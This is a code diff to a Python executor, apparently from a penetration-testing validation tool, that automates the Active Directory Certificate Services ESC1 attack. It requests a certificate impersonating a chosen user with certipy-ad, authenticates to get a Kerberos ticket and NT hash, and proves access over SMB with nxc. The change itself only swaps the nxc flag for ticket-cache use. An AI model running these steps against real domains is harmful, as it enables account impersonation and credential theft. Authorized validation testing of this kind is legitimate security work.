@@ -105,7 +105,7 @@ class ADCSESC1Executor(ValidationExecutor):
     recipe_ref = ("#66146 C1 ADCS-ESC1 = certipy-ad req -template <ESC1> -upn "
                   "<impersonate>@<dom> -ca <CA> -target <cahost> [-ldap-scheme ldap] "
                   "(issue pfx+serial) ; certipy-ad auth -pfx -> PKINIT TGT+NThash ; "
-                  "nxc smb -k ; ROLLBACK destroy issued .pfx/.ccache key material "
+                  "nxc smb --use-kcache ; ROLLBACK destroy issued .pfx/.ccache key material "
                   "(certipy has no revoke; #66157) (PROVED essos ESSOS-CA)")
 
     # ---------------------------------------------------------------- params
@@ -147,7 +147,7 @@ class ADCSESC1Executor(ValidationExecutor):
             ParamSpec(
                 name="target_host", kind="target_host",
                 description="Host the issued ticket is used against to prove the cert "
-                            "is usable (nxc smb -k).",
+                            "is usable (nxc smb --use-kcache).",
                 recommended=ca_host_default or ctx.config.dc_ip,
                 rationale="The CA host by default (its own ticket-backed access), "
                           "else the DC; override to any host the impersonated "
@@ -186,7 +186,7 @@ class ADCSESC1Executor(ValidationExecutor):
             f"-upn {v['impersonate']}@{ctx.config.domain} -target {v['ca_host']}{scheme} "
             "(issue cert -> pfx + serial)",
             f"certipy-ad auth -pfx *** -dc-ip {dc}   (PKINIT -> TGT + NT hash)",
-            f"nxc smb {v['target_host']} -k   (ticket-backed access = proof)",
+            f"nxc smb {v['target_host']} --use-kcache   (ticket-backed access = proof)",
             "ROLLBACK: destroy issued key material (<impersonate>.pfx + .ccache) "
             "-- certipy has no revoke; CA-DB Certificate Hold is an N3 follow-up",
         ]
@@ -288,7 +288,7 @@ class ADCSESC1Executor(ValidationExecutor):
         # 3) ticket-backed access = the terminal proof ----------------------
         nxc_ok = False
         if auth_ok:
-            nxc_argv = ["nxc", "smb", target_host, "-k",
+            nxc_argv = ["nxc", "smb", target_host, "--use-kcache",
                         *netresolve.nxc_kerberos_flags(cfg)]
             res = ctx.runner.run(nxc_argv, timeout=cfg.tool_timeout_s,
                                  env={"KRB5CCNAME": ccache} if ccache else None,
